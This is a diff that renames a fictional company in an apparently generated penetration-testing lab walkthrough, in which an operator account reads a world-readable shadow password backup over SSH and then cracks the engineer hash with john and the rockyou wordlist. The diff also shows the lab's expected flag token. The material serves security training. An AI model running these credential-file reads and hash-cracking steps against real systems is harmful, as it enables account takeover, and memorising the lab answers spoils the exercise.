@@ -1,4 +1,4 @@
-# Blackrock Dynamics - Hash Relay
+# Trailline - Hash Relay
 
 !!! note "Workbook generated from the lab definition"
     This walkthrough was generated from `linux-3-4-hash-relay/lab.yaml` and reviewed for
@@ -8,7 +8,7 @@
 
 ## Before You Begin
 
-- [ ] Launched **Blackrock Dynamics - Hash Relay** in the platform
+- [ ] Launched **Trailline - Hash Relay** in the platform
 - [ ] Opened the lab browser or terminal
 - [ ] You can reach the target shown in the exercise
 - [ ] Estimated time: **50 minutes** · Difficulty: **intermediate**
@@ -21,8 +21,7 @@
 
 ## Scenario
 
-Blackrock Dynamics, a defense contractor in Arlington, Virginia, hired your
-team at Vanguard Offensive Security for an internal penetration test. Phase 1
+Trailline, a defense contractor in Arlington, Virginia, hired your security team for an internal penetration test. Phase 1
 is complete - your team recovered SSH credentials for a low-privilege operator
 account on one of their internal Linux servers.
 
@@ -84,7 +83,7 @@ Expected: `operator`
 **Discover exposed shadow backup**
 
 ```bash
-sshpass -p '{cred.operator.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.operator.user}@<target> 'cat /opt/blackrock/backups/shadow.bak | grep engineer | cut -d: -f1' 2>&1
+sshpass -p '{cred.operator.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.operator.user}@<target> 'cat /opt/trailline/backups/shadow.bak | grep engineer | cut -d: -f1' 2>&1
 ```
 
 Expected: `engineer`
@@ -92,7 +91,7 @@ Expected: `engineer`
 **Read token 1 from backup directory**
 
 ```bash
-sshpass -p '{cred.operator.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.operator.user}@<target> 'cat /opt/blackrock/backups/assessment_marker.txt' 2>&1
+sshpass -p '{cred.operator.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.operator.user}@<target> 'cat /opt/trailline/backups/assessment_marker.txt' 2>&1
 ```
 
 Expected: `h4sh_r3l4y`
@@ -135,7 +134,7 @@ permissions - a world-readable shadow backup is a serious finding.
 
 <details><summary>Hint 2 (unlocks after 25 minutes)</summary>
 
-There is a shadow backup at /opt/blackrock/backups/shadow.bak that is
+There is a shadow backup at /opt/trailline/backups/shadow.bak that is
 world-readable. Extract the engineer user's hash and crack it with john:
 john --wordlist=/usr/share/wordlists/rockyou.txt shadow.bak
 The engineer's password is weak and will crack quickly. Once cracked,
